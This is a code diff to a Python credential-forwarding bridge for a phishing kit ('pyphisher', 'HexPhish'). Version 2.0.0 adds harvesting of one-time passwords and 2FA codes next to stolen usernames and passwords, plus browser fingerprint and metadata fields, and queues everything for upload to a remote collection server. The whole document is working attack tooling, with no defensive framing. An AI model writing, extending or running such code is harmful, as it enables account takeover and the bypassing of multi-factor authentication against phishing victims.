@@ -21,7 +21,7 @@ from pathlib import Path
 from urllib import error as urlerror
 from urllib import request as urlrequest
 
-VERSION = "1.0.0"
+VERSION = "2.0.0"
 DEFAULT_SOURCE = "pyphisher"
 DEFAULT_FLUSH_INTERVAL = 15
 MAX_BACKOFF_SECONDS = 300
@@ -56,6 +56,7 @@ def load_config(path: str | os.PathLike | None = None) -> dict:
         "campaign": "",
         "target": "",
         "source": DEFAULT_SOURCE,
+        "variant": "",
         "enabled": True,
         "queue_path": "",
         "flush_interval": DEFAULT_FLUSH_INTERVAL,
@@ -93,6 +94,7 @@ def load_config(path: str | os.PathLike | None = None) -> dict:
     cfg["campaign"] = str(cfg.get("campaign") or "").strip()
     cfg["target"] = str(cfg.get("target") or "").strip()
     cfg["source"] = str(cfg.get("source") or DEFAULT_SOURCE).strip() or DEFAULT_SOURCE
+    cfg["variant"] = str(cfg.get("variant") or "").strip()
 
     if not cfg.get("queue_path"):
         base_dir = config_path.parent if config_path else Path.cwd()
@@ -121,6 +123,7 @@ _USERNAME_KEYS = {
     "phone", "phonenumber", "number", "mobile", "id", "account", "name",
 }
 _PASSWORD_KEYS = {"password", "pass", "passwd", "pwd", "pin", "secret", "passcode"}
+_OTP_KEYS = {"otp", "code", "verificationcode", "verifycode", "2fa", "mfa", "authcode", "token"}
 _IPV4_RE = re.compile(r"(?<![\d.])(?:\d{1,3}\.){3}\d{1,3}(?![\d.])")
 
 
@@ -153,16 +156,21 @@ def parse_credential(raw: str) -> dict:
 
     username = ""
     password = ""
+    otp = ""
     for key, value in fields.items():
         if not username and key in _USERNAME_KEYS:
             username = value
         elif not password and key in _PASSWORD_KEYS:
             password = value
+        elif not otp and key in _OTP_KEYS:
+            otp = value
 
     if not username and unlabeled:
         username = unlabeled[0]
-    if not password and len(unlabeled) > 1:
+    if not password and not otp and len(unlabeled) > 1:
         password = unlabeled[1]
+    if not otp and len(unlabeled) > 2 and password:
+        otp = unlabeled[2]
 
     extra = {
         key: value
@@ -172,6 +180,7 @@ def parse_credential(raw: str) -> dict:
     return {
         "username": username[:1000],
         "password": password[:1000],
+        "otp": otp[:200],
         "extra": extra,
     }
 
@@ -203,9 +212,9 @@ def parse_ip(raw: str) -> str:
 
 
 def _dedupe_hash(kind: str, campaign: str, target: str, username: str, password: str,
-                 ip: str, raw: str) -> str:
+                 ip: str, raw: str, otp: str = "") -> str:
     joined = "\x1f".join(
-        [kind or "", campaign or "", target or "", username or "", password or "", ip or "", raw or ""]
+        [kind or "", campaign or "", target or "", username or "", password or "", ip or "", raw or "", otp or ""]
     )
     return hashlib.sha256(joined.encode("utf-8", "replace")).hexdigest()
 
@@ -250,6 +259,10 @@ class Queue:
                     password TEXT NOT NULL DEFAULT '',
                     ip TEXT NOT NULL DEFAULT '',
                     raw TEXT NOT NULL DEFAULT '',
+                    otp TEXT NOT NULL DEFAULT '',
+                    variant TEXT NOT NULL DEFAULT '',
+                    fp TEXT NOT NULL DEFAULT '',
+                    meta TEXT NOT NULL DEFAULT '',
                     source TEXT NOT NULL DEFAULT '',
                     dedupe TEXT NOT NULL UNIQUE,
                     attempts INTEGER NOT NULL DEFAULT 0,
@@ -263,6 +276,11 @@ class Queue:
             conn.execute(
                 "CREATE INDEX IF NOT EXISTS idx_queue_pending ON queue(sent, next_attempt_at)"
             )
+            # Migrate queues created by HexPhish v1 (no-op when columns already exist).
+            existing = {row[1] for row in conn.execute("PRAGMA table_info(queue)").fetchall()}
+            for column in ("otp", "variant", "fp", "meta"):
+                if column not in existing:
+                    conn.execute(f"ALTER TABLE queue ADD COLUMN {column} TEXT NOT NULL DEFAULT ''")
 
     def enqueue(self, event: dict) -> bool:
         """Insert an event unless an identical one is already queued/sent."""
@@ -274,13 +292,17 @@ class Queue:
             event.get("password", ""),
             event.get("ip", ""),
             event.get("raw", ""),
+            event.get("otp", ""),
         )
+        meta = event.get("meta", "")
+        if isinstance(meta, (dict, list)):
+            meta = json.dumps(meta, ensure_ascii=False, separators=(",", ":"))
         with self._lock, self._db() as conn:
             cursor = conn.execute(
                 """
                 INSERT OR IGNORE INTO queue
-                    (created_at, kind, campaign, target, username, password, ip, raw, source, dedupe)
-                VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
+                    (created_at, kind, campaign, target, username, password, ip, raw, otp, variant, fp, meta, source, dedupe)
+                VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)
                 """,
                 (
                     now_iso(),
@@ -290,7 +312,11 @@ class Queue:
                     str(event.get("username") or ""),
                     str(event.get("password") or ""),
                     str(event.get("ip") or ""),
-                    str(event.get("raw") or ""),
+                    str(event.get("raw") or "")[:8000],
+                    str(event.get("otp") or "")[:200],
+                    str(event.get("variant") or "")[:32],
+                    str(event.get("fp") or "")[:128],
+                    str(meta or "")[:8000],
                     str(event.get("source") or DEFAULT_SOURCE),
                     dedupe,
                 ),
@@ -360,10 +386,22 @@ def post_event(cfg: dict, event: dict) -> int:
         "target": event.get("target") or "",
         "username": event.get("username") or "",
         "password": event.get("password") or "",
+        "otp": event.get("otp") or "",
+        "variant": event.get("variant") or "",
         "ip": event.get("ip") or "",
         "raw": event.get("raw") or "",
         "source": event.get("source") or DEFAULT_SOURCE,
     }
+    if event.get("fp"):
+        payload["fp"] = event.get("fp")
+    meta_raw = event.get("meta")
+    if meta_raw:
+        try:
+            meta_obj = json.loads(meta_raw) if isinstance(meta_raw, str) else meta_raw
+            if isinstance(meta_obj, dict):
+                payload["meta"] = meta_obj
+        except (TypeError, ValueError):
+            pass
     data = json.dumps(payload, ensure_ascii=False).encode("utf-8", "replace")
     request = urlrequest.Request(
         url,
@@ -442,12 +480,16 @@ class Bridge:
                         password: str | None = None, source: str | None = None) -> bool:
         text = "" if raw is None else str(raw)
         parsed = parse_credential(text)
+        # Blocks that carry only a username + OTP/code are synced as their own kind.
+        kind = "otp" if parsed.get("otp") and not parsed.get("password") and password is None else "credential"
         event = {
-            "kind": "credential",
+            "kind": kind,
             "campaign": self.cfg.get("campaign", "") if campaign is None else campaign,
             "target": self.cfg.get("target", "") if target is None else target,
             "username": parsed["username"] if username is None else username,
             "password": parsed["password"] if password is None else password,
+            "otp": parsed.get("otp", ""),
+            "variant": self.cfg.get("variant", ""),
             "ip": "",
             "raw": text[:8000],
             "source": self.cfg.get("source", DEFAULT_SOURCE) if source is None else source,
@@ -463,6 +505,8 @@ class Bridge:
             "target": self.cfg.get("target", "") if target is None else target,
             "username": "",
             "password": "",
+            "otp": "",
+            "variant": self.cfg.get("variant", ""),
             "ip": parse_ip(text) if ip is None else ip,
             "raw": text[:8000],
             "source": self.cfg.get("source", DEFAULT_SOURCE) if source is None else source,
@@ -476,6 +520,10 @@ class Bridge:
             "target": fields.get("target", self.cfg.get("target", "")),
             "username": fields.get("username", ""),
             "password": fields.get("password", ""),
+            "otp": fields.get("otp", ""),
+            "variant": fields.get("variant", self.cfg.get("variant", "")),
+            "fp": fields.get("fp", ""),
+            "meta": fields.get("meta", ""),
             "ip": fields.get("ip", ""),
             "raw": (raw or "")[:8000],
             "source": fields.get("source", self.cfg.get("source", DEFAULT_SOURCE)),
